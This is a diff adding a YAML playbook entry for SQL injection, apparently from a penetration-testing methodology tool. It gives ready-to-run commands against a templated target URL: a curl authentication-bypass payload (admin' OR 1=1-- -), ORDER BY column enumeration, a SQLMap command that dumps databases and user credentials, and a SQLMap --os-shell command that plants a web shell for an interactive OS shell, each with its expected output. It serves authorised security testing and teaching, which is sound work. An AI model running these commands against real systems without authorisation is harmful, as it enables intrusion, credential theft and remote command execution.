@@ -1,0 +1,70 @@
+id: sqli-sqlmap
+title: SQL Injection & SQLMap Exploitation
+category: web
+description: Methodology for SQL Injection vulnerabilities. Covers authentication bypasses, manual UNION column extraction, database fingerprinting, automated SQLMap dumping, and OS shells.
+triggers:
+  ports:
+    - 80
+    - 443
+    - 8000
+    - 8080
+    - 8443
+    - 8978
+tags:
+  - sqli
+  - sqlmap
+  - database
+  - web
+techniques:
+  - id: sqli-auth-bypass
+    title: Authentication Form SQL Bypass
+    phase: exploitation
+    purpose: Bypass login authentication by injecting boolean tautology payloads into username/password parameters.
+    commands:
+      - cmd: curl -s -X POST -d "username=admin' OR 1=1-- -&password=foo" "{{TARGET_URL}}/login.php" -i
+    expectedOutput:
+      - HTTP/1.1 302 Found
+      - 'Location: dashboard.php'
+      - 'Set-Cookie: session=eyJ...'
+    commonMistakes:
+      - 'Not testing comment variations for different database engines: MySQL (`-- -`, `#`), MSSQL (`--`), SQLite (`--`).'
+    references:
+      - https://portswigger.net/web-security/sql-injection
+  - id: sqli-union-columns
+    title: Manual Column Count Discovery (ORDER BY)
+    phase: enumeration
+    purpose: Determine the exact number of columns returned by the query by incrementing `ORDER BY N` until an error occurs.
+    commands:
+      - cmd: curl -s "{{TARGET_URL}}/search.php?id=1' ORDER BY 5-- -"
+    expectedOutput:
+      - Unknown column 5 in order clause (Means query has exactly 4 columns)
+    commonMistakes:
+      - Column indexing is 1-based; if ORDER BY 5 errors but ORDER BY 4 succeeds, you have 4 columns.
+    references:
+      - https://portswigger.net/web-security/sql-injection
+  - id: sqli-sqlmap-dump
+    title: Automated Database Dump (SQLMap)
+    phase: exploitation
+    purpose: Use SQLMap to automatically enumerate DBMS databases, tables, and dump application user credentials.
+    commands:
+      - cmd: sqlmap -u "{{TARGET_URL}}/search.php?id=1" --batch --dbs --dump
+    expectedOutput:
+      - '[+] Available databases: [app_db, mysql, information_schema]'
+      - 'Database: app_db | Table: users | 2 entries dumped'
+    commonMistakes:
+      - Not passing session cookies with `--cookie` when scanning authenticated endpoints.
+    references:
+      - https://portswigger.net/web-security/sql-injection
+  - id: sqli-os-shell
+    title: SQLMap Interactive OS Shell Drop
+    phase: exploitation
+    purpose: Upload a web shell via SQL injection (INTO OUTFILE / xp_cmdshell) to obtain an interactive operating system shell.
+    commands:
+      - cmd: sqlmap -u "{{TARGET_URL}}/search.php?id=1" --os-shell --batch
+    expectedOutput:
+      - '[+] Which web application language does the web server support? [1] PHP'
+      - os-shell> whoami
+    commonMistakes:
+      - Requires writable directory permission in webroot or database administrative privileges.
+    references:
+      - https://portswigger.net/web-security/sql-injection
